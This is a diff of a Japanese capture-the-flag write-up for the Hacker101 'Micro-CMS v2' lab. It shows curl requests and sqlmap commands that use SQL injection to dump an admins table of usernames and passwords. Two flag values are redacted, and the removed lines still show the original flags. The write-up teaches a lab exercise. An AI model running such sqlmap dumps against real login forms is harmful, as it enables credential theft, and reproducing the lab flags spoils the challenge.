@@ -1,5 +1,8 @@
 # Micro-CMS v2
 
+#SQLi 脆弱性を突いてID/Passwordを盗み取る問題。
+SQLiは #sqlmap を使って解析した。
+
 ## edit 画面
 
 edit画面にアクセスすると、login画面にリダイレクトされる。
@@ -32,7 +35,7 @@ Note: Unnecessary use of -X or --request, GET is already inferred.
 <p>You should be redirected automatically to target URL: <a href="/login">/login</a>.  If not click the link.
 ```
 
-edit画面にPOSTメソッドを送るとフラグがしゅとくできた。
+edit画面にPOSTメソッドを送るとFlag0が取得できた。
 
 ```bash
 ┌──(kali㉿kali)-[~/hackeone/Micro-CMS_v2]
@@ -53,7 +56,7 @@ edit画面にPOSTメソッドを送るとフラグがしゅとくできた。
 < Connection: keep-alive
 < 
 * Connection #0 to host 35.227.24.107 left intact
-^FLAG^fe951b128c6a7511461119901c3812efe86a80bfb7ea3412cfbfc4be8ac56225$FLAG$
+^FLAG^XXXXXXX$FLAG$
 ```
 
 ## login画面
@@ -92,6 +95,8 @@ Table: admins
 +----------+--------------+
 ```
 
+```--dump```をつけてカラムを表示でき、username/passwordが取得できた。
+
 ```bash
 $ sqlmap --url http://35.227.24.107/1ad67d1019/login --data="username=aaa&password=bbb" -D level2 -T admins --columns -C id,paddword,username --dump
 Database: level2                                                                    
@@ -104,9 +109,12 @@ Table: admins
 +----+----------+----------+  
 ```
 
+```--dump-all```をつけると、色々なログの中にFlag1があった。
+
 ```bash
 $ sqlmap --url http://35.227.24.107/1ad67d1019/login --data="username=aaa&password=bbb" -D level2 -T admins --columns -C id,paddword,username --dump-all
 
-^FLAG^b34a83142e86b570420f2d4bcad0b7d29f9060bbcfdb464c3d8f732597716759$FLAG$
+^FLAG^XXXXXX$FLAG$
 ```
 
+あとは、WEBのログイン画面から、上記username/passwordを使って入ると、FLAG2が表示されてゲームクリアとなった。
